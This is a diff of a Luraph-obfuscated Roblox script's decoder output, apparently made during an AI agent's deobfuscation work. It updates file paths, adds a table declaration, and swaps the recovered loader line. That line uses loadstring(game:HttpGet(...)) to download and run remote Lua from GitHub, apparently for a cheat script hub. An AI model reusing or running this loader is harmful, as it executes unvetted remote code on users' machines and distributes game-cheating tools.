@@ -2,12 +2,12 @@
 -- input: C:\Users\Admin\.gemini\antigravity\brain\6ee764d9-85da-41a7-8e39-b1e9dd5aa5fc\scratch\kaitun_stage2.lua (2089143 bytes, sha256 c22f48400561a3bd)
 -- dispatcher: :eK()  env entries: 291  blob field: RK (1867696 chars)
 -- stage-1: subst=10 entries, base85 offset=37 perm=[0, 3, 2, 1, 4] -> 1494256 bytes (sha256 a6a85773421891e8)
--- protos source: C:\Users\Admin\.gemini\antigravity\scratch\luraph_v15_decoder\out_stage2\kaitun_stage2_capture.json (dynamic) (1 protos)  opcode map: 99 ops
+-- protos source: C:\Users\Admin\.gemini\antigravity\scratch\luraph_v15_decoder\out_stage2_v2\kaitun_stage2_capture.json (dynamic) (1 protos)  opcode map: 99 ops
 
 -- ===== loader (from payload head) =====
 task.spawn(function()
     pcall(function()
-        loadstring(game:HttpGet("https://raw.githubusercontent.com/traurobloxdeptrai/traukhoaito/refs/heads/main/anhdomixi.lua"))()
+        loadstring(game:HttpGet("https://raw.githubusercontent.com/LongDo8593/DTL-HUB/refs/heads/main/anhdomixi.luau"))()
     end)
 end)
 -- This file was protected using Luraph Obfuscator v15.2 [https://lura.ph/]
@@ -16,6 +16,10 @@ end)
 -- Extracted statically from the env table; 3-level maker shape
 -- function(...) return function(...) ... return function(...) <body> end end end.
 -- Upvalue cells appear as cell[4][cell[6]] (kept verbatim).
+-- The table is declared before the makers are assigned so the
+-- file loads without "attempt to index nil".  Upvalue cells are
+-- runtime values (the VM passes them into the makers).
+local Native = {}
 
 -- Native[5] ([5] key, 483 bytes)
 Native [5] = function (t ,t ,t )
